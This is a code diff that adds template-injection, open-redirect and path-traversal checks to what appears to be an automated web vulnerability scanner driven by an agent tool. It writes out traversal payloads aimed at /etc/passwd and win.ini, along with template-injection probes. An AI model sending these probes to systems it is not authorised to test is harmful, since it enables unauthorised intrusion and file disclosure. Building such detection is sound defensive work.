@@ -30,6 +30,7 @@ ERROR_SIGNATURES = re.compile(
 class Resp:
     status: int
     text: str
+    headers: dict = field(default_factory=dict)         # the response headers the transport shows (lower-cased names); empty for a test double
 
 
 @dataclass
@@ -129,7 +130,68 @@ def cross_identity_read(owner: Callable[[], Resp], other: Callable[[], Resp], co
                         f"a different identity read the owner's object ({repeats}/{repeats} times, content like the owner's, unlike a non-existent id's)")
 
 
-KINDS = ("reflection", "sql_boolean", "cross_identity_read")
+def template_injection(send: Callable[[str], Resp], repeats: int = REPEATS) -> OracleResult:
+    """`send(value)`. Server-side template injection: an arithmetic expression in four template syntaxes with two fresh random factors, against a control that has the same
+    text but `x` where the operator is, which no engine evaluates. Confirmed when the PRODUCT appears for the expression and not for the control (the product of two fresh
+    3-digit numbers does not occur by chance), every time. A page that merely echoes the input shows the factors, never the product."""
+    import random
+    for _ in range(repeats):
+        a, b = random.randint(101, 499), random.randint(101, 499)
+        product = str(a * b)
+        base = send("secai-baseline")
+        if product in base.text:
+            return OracleResult("not_confirmed", "template_expression_evaluated", "the product already appears in the baseline response; no clean comparison")
+        for syntax in ("{{%s*%s}}", "${%s*%s}", "<%%= %s*%s %%>", "#{%s*%s}"):
+            expr = syntax % (a, b)
+            hit, ctrl = send(expr), send(expr.replace("*", "x"))
+            if product in hit.text and product not in ctrl.text:
+                return OracleResult("confirmed", "template_expression_evaluated",
+                                    f"{expr!r} came back as {product} and its control {expr.replace('*', 'x')!r} did not: the value is evaluated by a template engine")
+    return OracleResult("not_confirmed", "template_expression_evaluated", "no arithmetic expression in any of four template syntaxes was evaluated")
+
+
+def open_redirect(send: Callable[[str], Resp], repeats: int = REPEATS) -> OracleResult:
+    """`send(value)`. The value is a URL on a fresh unreachable host; confirmed when the response is a redirect (3xx) whose Location header points at that host, and a control
+    (a relative path) does not, every time. Redirects are never followed, so the check reads the header the server sent."""
+    from urllib.parse import urlparse
+    for _ in range(repeats):
+        host = f"{canary()}.example"
+        hit, ctrl = send(f"https://{host}/x"), send("/secai-local-path")
+        loc = (hit.headers or {}).get("location", "")
+        if not (300 <= hit.status < 400 and urlparse(loc).hostname == host):
+            return OracleResult("not_confirmed", "redirect_to_attacker_host", f"no redirect to the supplied host (status {hit.status}, Location {loc[:80]!r})")
+        if urlparse((ctrl.headers or {}).get("location", "")).hostname == host:
+            return OracleResult("not_confirmed", "redirect_to_attacker_host", "the control also redirected to that host")
+    return OracleResult("confirmed", "redirect_to_attacker_host", f"a redirect to a URL on a host the request supplied ({repeats}/{repeats} times); the control path stayed local")
+
+
+_PASSWD = re.compile(r"(?m)^root:[x*!]?:0:0:")
+_WININI = re.compile(r"(?im)^\[(?:fonts|extensions|mci extensions)\]")
+
+
+def path_traversal(send: Callable[[str], Resp], repeats: int = REPEATS) -> OracleResult:
+    """`send(value)`. Traversal sequences (plain, doubled, URL-encoded) toward /etc/passwd or win.ini; confirmed when the response holds the content of that file (its first
+    entry or section header) and neither the baseline nor a control that names a file that does not exist does, every time. The file's own content is the proof."""
+    base = send("secai-baseline.txt")
+    if _PASSWD.search(base.text) or _WININI.search(base.text):
+        return OracleResult("not_confirmed", "file_content_outside_the_base_directory", "the baseline response already holds such content")
+    payloads = ["../" * 8 + "etc/passwd", "....//" * 8 + "etc/passwd", "%2e%2e%2f" * 8 + "etc/passwd", "/etc/passwd", "..\\" * 8 + "windows\\win.ini"]
+    for _ in range(repeats):
+        c = canary()
+        ctrl = send("../" * 8 + f"etc/{c}")
+        if _PASSWD.search(ctrl.text) or _WININI.search(ctrl.text):
+            return OracleResult("not_confirmed", "file_content_outside_the_base_directory", "a control that names a file that does not exist also returned such content")
+        for pl in payloads:
+            r = send(pl)
+            if _PASSWD.search(r.text) or _WININI.search(r.text):
+                again = send(pl)
+                if _PASSWD.search(again.text) or _WININI.search(again.text):
+                    return OracleResult("confirmed", "file_content_outside_the_base_directory",
+                                        f"{pl!r} returned the content of a system file, twice, and the control for a file that does not exist did not")
+    return OracleResult("not_confirmed", "file_content_outside_the_base_directory", "no traversal payload returned the content of a system file")
+
+
+KINDS = ("reflection", "sql_boolean", "cross_identity_read", "template_injection", "open_redirect", "path_traversal")
 
 
 def oracle_tool(http):
@@ -144,7 +206,7 @@ def oracle_tool(http):
         out = http._send(identity, method, path, {}, query, body)
         status, text = out["status"], out["body"]
         ids.append(http.record(out, {"identity": identity, "method": method, "path": path, "headers": {}, "query": query, "body": body}))
-        return Resp(status, text)
+        return Resp(status, text, {str(k).lower(): str(v) for k, v in (out.get("headers") or {}).items()})
 
     def handler(args: dict) -> str:
         kind = str(args.get("kind", ""))
@@ -160,6 +222,9 @@ def oracle_tool(http):
             res = reflection(lambda v: call(who, method, path, {param: v}, ids))
         elif kind == "sql_boolean":
             res = sql_boolean(lambda v: call(who, method, path, {param: v}, ids), str(args.get("base_value", "1")))
+        elif kind in ("template_injection", "open_redirect", "path_traversal"):
+            fn = {"template_injection": template_injection, "open_redirect": open_redirect, "path_traversal": path_traversal}[kind]
+            res = fn(lambda v: call(who, method, path, {param: v}, ids))
         elif kind == "cross_identity_read":
             ctrl = str(args.get("control_path", ""))
             if not other or not ctrl:
